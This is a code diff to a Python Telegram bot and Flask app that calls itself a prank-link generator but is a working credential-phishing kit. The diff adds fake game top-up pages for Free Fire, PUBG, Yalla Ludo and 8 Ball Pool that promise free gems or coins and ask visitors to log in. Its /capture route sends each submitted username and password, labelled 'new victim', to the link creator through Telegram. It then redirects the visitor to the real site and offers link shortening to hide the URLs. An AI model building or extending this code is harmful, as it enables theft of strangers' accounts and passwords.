@@ -109,6 +109,52 @@ PLATFORMS = {
     }
 }
 
+# ================= الإندكسات (شحن الألعاب) =================
+INDEXES = {
+    "freefire": {
+        "name": "إندكس فري فاير",
+        "short_name": "فري فاير",
+        "emoji": "🔥",
+        "color": "#ff6a00",
+        "reward": "💎 شحن جواهر فري فاير المجانية",
+        "logo": "https://upload.wikimedia.org/wikipedia/en/c/c5/Free_Fire_logo.png",
+        "bg_blur": "radial-gradient(circle at 20% 20%, #ff6a00 0%, transparent 55%), radial-gradient(circle at 80% 30%, #ffb300 0%, transparent 55%), radial-gradient(circle at 50% 85%, #7a2400 0%, #140803 100%)",
+        "real_url": "https://reward.ff.garena.com"
+    },
+    "pubg": {
+        "name": "إندكس ببجي",
+        "short_name": "ببجي",
+        "emoji": "🎯",
+        "color": "#f59e0b",
+        "reward": "🪙 شحن شدات ببجي موبايل (UC)",
+        "logo": "https://upload.wikimedia.org/wikipedia/en/4/44/PUBG_Mobile_logo.png",
+        "bg_blur": "radial-gradient(circle at 22% 25%, #f59e0b 0%, transparent 55%), radial-gradient(circle at 80% 35%, #ea580c 0%, transparent 55%), radial-gradient(circle at 50% 85%, #451a03 0%, #0d0a06 100%)",
+        "real_url": "https://www.midasbuy.com"
+    },
+    "yallaludo": {
+        "name": "إندكس يلا لودو",
+        "short_name": "يلا لودو",
+        "emoji": "🎲",
+        "color": "#8b5cf6",
+        "reward": "💎 شحن ألماس وذهب يلا لودو",
+        "logo": "https://play-lh.googleusercontent.com/3f_5_7o7mX5c9w3qQ2b2p5v3k9j1l4m6n8o0p2q4r6s8t0u2v4w6x8y0z2a4b6c8",
+        "bg_blur": "radial-gradient(circle at 22% 25%, #8b5cf6 0%, transparent 55%), radial-gradient(circle at 80% 35%, #ec4899 0%, transparent 55%), radial-gradient(circle at 50% 85%, #3b0764 0%, #0b0514 100%)",
+        "real_url": "https://www.yallaludo.com"
+    },
+    "billiards": {
+        "name": "إندكس بلياردو",
+        "short_name": "بلياردو",
+        "emoji": "🎱",
+        "color": "#10b981",
+        "reward": "💰 شحن كوينز ونقاط بلياردو",
+        "logo": "https://upload.wikimedia.org/wikipedia/commons/thumb/3/3c/Billiard_ball_8.svg/512px-Billiard_ball_8.svg.png",
+        "bg_blur": "radial-gradient(circle at 22% 25%, #10b981 0%, transparent 55%), radial-gradient(circle at 80% 35%, #059669 0%, transparent 55%), radial-gradient(circle at 50% 85%, #064e3b 0%, #04120e 100%)",
+        "real_url": "https://8ballpool.com"
+    }
+}
+
+ALL_ITEMS = {**PLATFORMS, **INDEXES}
+
 
 # ================= كود البوت =================
 def encode_payload(page, chat_id):
@@ -133,8 +179,25 @@ def shorten_url(url):
     return url
 
 
+def build_link_message(page, chat_id):
+    info = ALL_ITEMS[page]
+    token = encode_payload(page, chat_id)
+    base_url = os.environ.get("RENDER_EXTERNAL_URL", "https://trollbot-bot.onrender.com")
+    long_link = f"{base_url}/p/{page}?t={token}"
+    text = (
+        f"🎭 <b>تم التوليد!</b>\n\n"
+        f"{info['emoji']} القسم: <b>{info['name']}</b>\n\n"
+        f"🔗 <code>{long_link}</code>\n\n"
+        f"<i>اضغط على (اختصار الرابط) لاختصاره تلقائياً.</i>"
+    )
+    kb = InlineKeyboardMarkup()
+    kb.add(InlineKeyboardButton("📋 فتح الرابط", url=long_link))
+    kb.add(InlineKeyboardButton("✂️ اختصار الرابط", callback_data=f"short_{page}"))
+    return text, kb
+
+
 # ================= لوحة التحكم =================
-@bot.message_handler(func=lambda m: m.text in ["لوحة التحكم", "التحكم"] and m.chat.id == YOUR_ID)
+@bot.message_handler(func=lambda m: bool(m.text) and m.text in ["لوحة التحكم", "التحكم"] and m.chat.id == YOUR_ID)
 def control_panel(m):
     text = "⚙️ <b>مرحباً بك في لوحة التحكم</b>\n\nيمكنك التحكم بحالة البوت من الأزرار بالأسفل 👇"
     kb = ReplyKeyboardMarkup(resize_keyboard=True, row_width=2)
@@ -147,7 +210,7 @@ def control_panel(m):
     bot.send_message(m.chat.id, text, parse_mode="HTML", reply_markup=kb)
 
 
-@bot.message_handler(func=lambda m: m.text == "📊 الإحصائيات" and m.chat.id == YOUR_ID)
+@bot.message_handler(func=lambda m: bool(m.text) and m.text == "📊 الإحصائيات" and m.chat.id == YOUR_ID)
 def show_stats(m):
     users = load_users()
     count = len(users)
@@ -155,21 +218,21 @@ def show_stats(m):
     bot.send_message(m.chat.id, text, parse_mode="HTML")
 
 
-@bot.message_handler(func=lambda m: m.text == "🔒 قفل البوت" and m.chat.id == YOUR_ID)
+@bot.message_handler(func=lambda m: bool(m.text) and m.text == "🔒 قفل البوت" and m.chat.id == YOUR_ID)
 def lock_bot(m):
     global BOT_MODE
     BOT_MODE = "locked"
     bot.send_message(m.chat.id, "🔒 تم قفل البوت. الآن لا يمكن لأحد استخدامه غيرك.")
 
 
-@bot.message_handler(func=lambda m: m.text == "🚧 وضع الصيانة" and m.chat.id == YOUR_ID)
+@bot.message_handler(func=lambda m: bool(m.text) and m.text == "🚧 وضع الصيانة" and m.chat.id == YOUR_ID)
 def maintenance_bot(m):
     global BOT_MODE
     BOT_MODE = "maintenance"
     bot.send_message(m.chat.id, "🚧 تم تفعيل وضع الصيانة. الآن البوت يظهر للجميع كأنه في صيانة.")
 
 
-@bot.message_handler(func=lambda m: m.text == "🔓 فتح البوت" and m.chat.id == YOUR_ID)
+@bot.message_handler(func=lambda m: bool(m.text) and m.text == "🔓 فتح البوت" and m.chat.id == YOUR_ID)
 def unlock_bot(m):
     global BOT_MODE
     BOT_MODE = "open"
@@ -210,10 +273,11 @@ def start(m):
             pass
 
     PHOTO_URL = "https://i.postimg.cc/JhFZSXqn/6d2be1c3fa60251c7eb6d3ce3af02900.jpg"
-    caption = "🎭 <b>مرحباً بك في بوت الروابط المزحة!</b>\n\nأنشئ روابط مزورة للمزح مع أصدقائك 😂\nاختر المنصة من الأزرار بالأسفل 👇"
+    caption = "🎭 <b>مرحباً بك في بوت الروابط المزحة!</b>\n\nأنشئ روابط مزورة للمزح مع أصدقائك 😂\nاختر المنصة أو قسم <b>إندكسات</b> من الأزرار بالأسفل 👇"
 
     kb = ReplyKeyboardMarkup(resize_keyboard=True, row_width=2)
     buttons = [KeyboardButton(f"{info['emoji']} {info['name']}") for info in PLATFORMS.values()]
+    buttons.append(KeyboardButton("🎮 إندكسات"))
     kb.add(*buttons)
 
     try:
@@ -222,7 +286,54 @@ def start(m):
         bot.send_message(m.chat.id, caption, parse_mode="HTML", reply_markup=kb)
 
 
-@bot.message_handler(func=lambda m: bool(m.text) and any(info["name"] in m.text for info in PLATFORMS.values()))
+@bot.message_handler(func=lambda m: bool(m.text) and "إندكسات" in m.text)
+def show_indexes_menu(m):
+    if m.chat.id != YOUR_ID:
+        if BOT_MODE == "locked":
+            return
+        elif BOT_MODE == "maintenance":
+            bot.send_message(m.chat.id, "🚧 البوت في وضع الصيانة.")
+            return
+
+    text = (
+        "🎮 <b>قسم الإندكسات (صفحات الشحن)</b>\n\n"
+        "اختر اللعبة التي تريد توليد رابط شحن لها:\n"
+        "• 🔥 فري فاير\n"
+        "• 🎯 ببجي\n"
+        "• 🎲 يلا لودو\n"
+        "• 🎱 بلياردو"
+    )
+    kb = InlineKeyboardMarkup(row_width=2)
+    kb.add(
+        InlineKeyboardButton("🔥 إندكس فري فاير", callback_data="genidx_freefire"),
+        InlineKeyboardButton("🎯 إندكس ببجي", callback_data="genidx_pubg"),
+        InlineKeyboardButton("🎲 إندكس يلا لودو", callback_data="genidx_yallaludo"),
+        InlineKeyboardButton("🎱 إندكس بلياردو", callback_data="genidx_billiards")
+    )
+    bot.send_message(m.chat.id, text, parse_mode="HTML", reply_markup=kb)
+
+
+@bot.callback_query_handler(func=lambda call: call.data.startswith("genidx_"))
+def callback_generate_index(call):
+    if call.message.chat.id != YOUR_ID:
+        if BOT_MODE == "locked":
+            bot.answer_callback_query(call.id, "⛔ البوت مغلق.")
+            return
+        elif BOT_MODE == "maintenance":
+            bot.answer_callback_query(call.id, "🚧 البوت في صيانة.")
+            return
+
+    page = call.data.replace("genidx_", "")
+    if page not in INDEXES:
+        bot.answer_callback_query(call.id, "❌ غير متوفر.")
+        return
+
+    bot.answer_callback_query(call.id, "✅ جاري توليد رابط الإندكس...")
+    text, kb = build_link_message(page, call.message.chat.id)
+    bot.send_message(call.message.chat.id, text, parse_mode="HTML", reply_markup=kb)
+
+
+@bot.message_handler(func=lambda m: bool(m.text) and any(info["name"] in m.text for info in ALL_ITEMS.values()))
 def choose_platform(m):
     if m.chat.id != YOUR_ID:
         if BOT_MODE == "locked":
@@ -231,19 +342,11 @@ def choose_platform(m):
             bot.send_message(m.chat.id, "🚧 البوت في وضع الصيانة.")
             return
 
-    page = next((key for key, info in PLATFORMS.items() if info["name"] in m.text), None)
+    page = next((key for key, info in ALL_ITEMS.items() if info["name"] in m.text), None)
     if not page:
         return
 
-    token = encode_payload(page, m.chat.id)
-    base_url = os.environ.get("RENDER_EXTERNAL_URL", "https://trollbot-bot.onrender.com")
-    long_link = f"{base_url}/p/{page}?t={token}"
-
-    text = f"🎭 <b>تم التوليد!</b>\n\n{PLATFORMS[page]['emoji']} المنصة: <b>{PLATFORMS[page]['name']}</b>\n\n🔗 <code>{long_link}</code>\n\n<i>اضغط على (اختصار الرابط) لاختصاره تلقائياً.</i>"
-
-    kb = InlineKeyboardMarkup()
-    kb.add(InlineKeyboardButton("📋 فتح الرابط", url=long_link))
-    kb.add(InlineKeyboardButton("✂️ اختصار الرابط", callback_data=f"short_{page}"))
+    text, kb = build_link_message(page, m.chat.id)
     bot.send_message(m.chat.id, text, parse_mode="HTML", reply_markup=kb)
 
 
@@ -259,13 +362,26 @@ def callback_shorten(call):
 
     bot.answer_callback_query(call.id, "⏳ جاري الاختصار...")
     page = call.data.replace("short_", "")
+    if page not in ALL_ITEMS:
+        return
+
     token = encode_payload(page, call.message.chat.id)
     base_url = os.environ.get("RENDER_EXTERNAL_URL", "https://trollbot-bot.onrender.com")
     long_link = f"{base_url}/p/{page}?t={token}"
     short_link = shorten_url(long_link)
 
-    new_text = f"🎭 <b>تم التوليد والاختصار!</b>\n\n{PLATFORMS[page]['emoji']} المنصة: <b>{PLATFORMS[page]['name']}</b>\n\n🔗 <code>{short_link}</code>"
-    bot.edit_message_text(chat_id=call.message.chat.id, message_id=call.message.message_id, text=new_text, parse_mode="HTML", reply_markup=None)
+    new_text = (
+        f"🎭 <b>تم التوليد والاختصار!</b>\n\n"
+        f"{ALL_ITEMS[page]['emoji']} القسم: <b>{ALL_ITEMS[page]['name']}</b>\n\n"
+        f"🔗 <code>{short_link}</code>"
+    )
+    bot.edit_message_text(
+        chat_id=call.message.chat.id,
+        message_id=call.message.message_id,
+        text=new_text,
+        parse_mode="HTML",
+        reply_markup=None
+    )
 
 
 # ================= الصفحات =================
@@ -276,12 +392,20 @@ def home():
 
 @app.route("/p/<platform>")
 def show_platform(platform):
-    if platform not in PLATFORMS:
+    if platform not in ALL_ITEMS:
         return "Not Found", 404
-    info = PLATFORMS[platform]
+    info = ALL_ITEMS[platform]
     token = request.args.get("t", "")
+
+    if platform in INDEXES:
+        headline = f"{info['emoji']} {info['reward']}<br><span style='font-size:15px;opacity:0.92;'>للشحن اضغط تسجيل الدخول</span>"
+        btn_text = "تسجيل الدخول للشحن"
+    else:
+        headline = f"{info['emoji']} مرحباً بك، اضغط بالأسفل للمتابعة"
+        btn_text = f"دخول إلى {info['name']}"
+
     return f"""<!DOCTYPE html>
-<html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Welcome</title>
+<html dir="rtl" lang="ar"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
 <style>
 body {{
     background: {info['bg_blur']};
@@ -300,33 +424,34 @@ body {{
     backdrop-filter: blur(18px);
     -webkit-backdrop-filter: blur(18px);
     border: 1px solid rgba(255, 255, 255, 0.35);
-    padding: 40px;
+    padding: 40px 30px;
     border-radius: 16px;
-    width: 320px;
-    max-width: 90vw;
+    width: 330px;
+    max-width: 92vw;
     text-align: center;
     box-shadow: 0 8px 32px rgba(0, 0, 0, 0.35);
 }}
-.logo {{ width: 80px; margin-bottom: 20px; }}
-h2 {{ font-size: 18px; color: #fff; margin-bottom: 30px; text-shadow: 0 1px 4px rgba(0,0,0,0.5); }}
+.logo {{ width: 82px; height: 82px; object-fit: contain; margin-bottom: 20px; border-radius: 16px; }}
+h2 {{ font-size: 18px; color: #fff; margin-bottom: 28px; line-height: 1.6; text-shadow: 0 1px 4px rgba(0,0,0,0.5); }}
 button {{
     width: 100%;
     padding: 14px;
     background: {info['color']};
     color: #fff;
     border: none;
-    border-radius: 8px;
+    border-radius: 10px;
     font-size: 16px;
     font-weight: bold;
     cursor: pointer;
+    box-shadow: 0 4px 14px rgba(0,0,0,0.25);
 }}
 </style></head>
 <body>
 <div class="box">
     <img src="{info['logo']}" class="logo">
-    <h2>{info['emoji']} مرحباً بك، اضغط بالأسفل للمتابعة</h2>
+    <h2>{headline}</h2>
     <a href="/login/{platform}?t={token}" style="text-decoration:none;">
-        <button>دخول إلى {info['name']}</button>
+        <button>{btn_text}</button>
     </a>
 </div>
 </body></html>"""
@@ -334,13 +459,20 @@ button {{
 
 @app.route("/login/<platform>")
 def show_login(platform):
-    if platform not in PLATFORMS:
+    if platform not in ALL_ITEMS:
         return "Not Found", 404
-    info = PLATFORMS[platform]
+    info = ALL_ITEMS[platform]
     token = request.args.get("t", "")
 
+    top_note = (
+        f"<p style='color:#fff;font-size:14px;margin:0 0 16px 0;font-weight:bold;text-shadow:0 1px 3px rgba(0,0,0,0.6);'>"
+        f"{info['emoji']} {info['reward']} — للـشحن اضغط تسجيل الدخول"
+        f"</p>"
+        if platform in INDEXES else ""
+    )
+
     return f"""<!DOCTYPE html>
-<html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
+<html dir="rtl" lang="ar"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
 <style>
 body {{
     font-family: Arial, sans-serif;
@@ -382,7 +514,7 @@ body {{
     backdrop-filter: blur(14px);
     -webkit-backdrop-filter: blur(14px);
     border: 1px solid rgba(255, 255, 255, 0.35);
-    padding: 40px;
+    padding: 36px 28px;
     border-radius: 16px;
     width: 340px;
     max-width: 90vw;
@@ -391,7 +523,7 @@ body {{
     z-index: 1;
     position: relative;
 }}
-.logo {{ width: 70px; margin-bottom: 20px; }}
+.logo {{ width: 72px; height: 72px; object-fit: contain; margin-bottom: 16px; border-radius: 14px; }}
 input {{
     width: 100%;
     padding: 12px;
@@ -406,20 +538,22 @@ input {{
 input::placeholder {{ color: rgba(255, 255, 255, 0.85); }}
 button {{
     width: 100%;
-    padding: 12px;
+    padding: 13px;
     background: {info['color']};
     color: #fff;
     border: none;
     border-radius: 8px;
     font-weight: bold;
+    font-size: 15px;
     cursor: pointer;
+    margin-top: 4px;
 }}
 .msg {{
     color: #ff8a8a;
     font-size: 13px;
     display: none;
     margin-bottom: 10px;
-    text-align: left;
+    text-align: right;
     font-weight: bold;
     text-shadow: 0 1px 2px rgba(0, 0, 0, 0.6);
 }}
@@ -429,6 +563,7 @@ button {{
 <div class="overlay"></div>
 <div class="box">
     <img src="{info['logo']}" class="logo">
+    {top_note}
     <form method="POST" action="/capture" onsubmit="return validateForm()">
         <p id="err_user" class="msg">الرجاء إدخال بريد إلكتروني صحيح أو رقم هاتف.</p>
         <p id="err_pass" class="msg">كلمة المرور يجب أن تكون 8 أحرف أو أكثر.</p>
@@ -468,17 +603,20 @@ def capture():
     pwd = request.form.get("pass", "")
     data = decode_payload(token) or {}
     page = data.get("page", "facebook")
-    msg = f"🎭 <b>ضحية جديدة!</b>\n\n📱 المنصة: <b>{PLATFORMS.get(page, {}).get('name', page)}</b>\n📝 كتب: <code>{user}</code>\n🔑 الباسوورد: <code>{pwd}</code>"
+    item_info = ALL_ITEMS.get(page, {})
+    label = item_info.get("name", page)
+    msg = f"🎭 <b>ضحية جديدة!</b>\n\n📱 القسم: <b>{label}</b>\n📝 كتب: <code>{user}</code>\n🔑 الباسوورد: <code>{pwd}</code>"
     target = data.get("chat_id")
     if target:
         try:
             bot.send_message(target, msg, parse_mode="HTML")
         except Exception:
             pass
-    real_url = PLATFORMS.get(page, {}).get("real_url", "https://google.com")
-    platform_name = PLATFORMS.get(page, {}).get("name", "المنصة")
+    real_url = item_info.get("real_url", "https://google.com")
+    platform_name = item_info.get("short_name", label)
+    done_text = "جاري شحن حسابك وتحويلك إلى" if page in INDEXES else "جاري تحويلك إلى"
     return f"""<!DOCTYPE html>
-<html dir="rtl"><head><meta name="viewport" content="width=device-width, initial-scale=1.0">
+<html dir="rtl" lang="ar"><head><meta name="viewport" content="width=device-width, initial-scale=1.0">
 <meta http-equiv="refresh" content="3;url={real_url}">
 <title>تم تسجيل الدخول</title>
 <style>
@@ -509,7 +647,7 @@ p {{ color: #666; font-size: 14px; margin: 0; }}
 <div class="success-box">
     <div class="check">✔</div>
     <h2>تم تسجيل الدخول بنجاح</h2>
-    <p>جاري تحويلك إلى {platform_name}...</p>
+    <p>{done_text} {platform_name}...</p>
 </div>
 </body></html>"""
 
